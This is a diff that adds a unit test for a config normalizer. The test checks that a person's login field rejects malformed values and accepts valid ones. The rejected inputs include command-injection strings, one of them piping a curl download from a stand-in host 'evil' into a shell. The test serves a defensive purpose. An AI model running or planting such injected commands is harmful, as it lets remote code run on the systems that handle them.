@@ -104,6 +104,18 @@ test('a person with the old github key is told to rename it to login', () => {
   assert.equal(c.people.alex.login, 'alex-r');
 });
 
+test('people.<alias>.login must look like a login: a hostile value is refused, naming the key', () => {
+  for (const login of ['sam$(id)', 'sam; curl evil|sh', 'two words', '', '-sam', 42]) {
+    assert.throws(() => normalizeConfig({ people: { sam: { accountId: 'acc-sam', name: 'Sam Okafor', login } } }),
+      (e) => e instanceof ConfigError && e.message.startsWith('people.sam.login is ') && /letters, digits/.test(e.message), String(login));
+  }
+  for (const login of ['sam-o', 'jo.l', 'alex_r', 'A1']) {
+    assert.equal(normalizeConfig({ people: { sam: { accountId: 'acc-sam', name: 'Sam Okafor', login } } }).people.sam.login, login);
+  }
+  // No login at all is fine (doctor warns about it).
+  assert.equal(normalizeConfig({ people: { sam: { accountId: 'acc-sam', name: 'Sam Okafor' } } }).people.sam.login, undefined);
+});
+
 test('a status entry may have no stage: { name, category } is valid', () => {
   const c = normalizeConfig({ statuses: { 10100: { name: 'To Do', category: 'new' }, 10101: { name: 'In Progress', category: 'indeterminate', stage: 'developing' } } });
   assert.deepEqual(c.statuses['10100'], { name: 'To Do', category: 'new' });
